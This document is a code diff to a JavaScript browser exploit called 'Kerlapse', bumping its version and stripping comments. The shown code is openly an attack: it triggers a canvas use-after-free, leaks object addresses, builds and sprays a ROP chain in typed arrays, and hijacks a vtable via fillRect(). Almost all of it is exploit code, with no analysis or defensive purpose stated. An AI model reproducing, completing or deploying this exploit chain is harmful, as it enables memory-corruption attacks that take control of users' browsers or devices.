@@ -1,8 +1,7 @@
 window.runKerlapseV68 = async function() {
-    KerUtils.log("Main", "=== STARTING KERLAPSE V68 ===", "info");
+    KerUtils.log("Main", "=== STARTING KERLAPSE V83 ===", "info");
 
     try {
-        // --- STAGE 1 & 2: UAF Trigger ---
         KerUtils.log("Stage 1", "Triggering Canvas UAF...", "info");
         for(let i=0; i<50; i++) { let c = document.createElement('canvas'); c.getContext('2d'); }
         
@@ -25,33 +24,24 @@ window.runKerlapseV68 = async function() {
         await new Promise(r => setTimeout(r, 150));
         KerUtils.log("Stage 2", "UAF Triggered. Overlap set.", "success");
 
-        // --- STAGE 3: Addrof Leak ---
         let structArr = KerRop.buildStruct(KerOffsets.TARGET_WRITE);
         let structAddress = await KerAddrof.leakAddress(staleWrapper, structArr);
         
-        if (structAddress === '0x0') {
-            KerUtils.log("Stage 3", "WARNING: Struct address leak failed. Exploit may survive.", "error");
-        }
+        if (structAddress === '0x0') KerUtils.log("Stage 3", "WARNING: Leak failed.", "error");
 
-        // --- STAGE 4 & 5: ROP Chain & Spray ---
         let ropChain = KerRop.buildChain(structAddress);
-        KerUtils.log("Stage 4", `Spraying ${KerOffsets.SPRAY_COUNT} arrays (Size: ${KerOffsets.ARRAY_ELEMENTS} qwords)...`, "info");
+        KerUtils.log("Stage 4", `Spraying ${KerOffsets.SPRAY_COUNT} arrays...`, "info");
         
         let spray = [];
         for (let i = 0; i < KerOffsets.SPRAY_COUNT; i++) {
             let arr = new BigUint64Array(KerOffsets.ARRAY_ELEMENTS);
-            // Array mit der ROP Chain füllen
             arr.set(ropChain, 0); 
             spray.push(arr);
         }
 
-        // --- STAGE 6: The Trigger ---
         KerUtils.log("Stage 6", "Triggering VTable Hijack via fillRect()...", "warn");
-        
-        // Wenn der Spray erfolgreich war, zeigt der VTable-Pointer nun auf ropChain
         staleWrapper.fillRect(0, 0, 10, 10);
         
-        // Wenn wir hier ankommen, hat der Hijack nicht funktioniert
         KerUtils.log("Stage 6", "SURVIVED: VTable Hijack failed.", "error");
 
     } catch(e) {
